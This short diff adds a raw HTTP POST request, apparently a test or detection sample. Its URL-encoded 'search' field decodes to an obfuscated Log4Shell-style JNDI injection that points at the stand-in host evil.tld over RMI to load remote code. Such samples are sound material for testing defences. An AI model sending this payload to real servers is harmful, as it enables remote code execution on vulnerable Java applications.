@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 106
+Connection: close
+
+search=%24%7B%24%7B%65%6E%76%3A%46%4F%4F%7D%6E%64%69%3A%72%6D%69%3A%2F%2F%65%76%69%6C%2E%74%6C%64%2F%61%7D
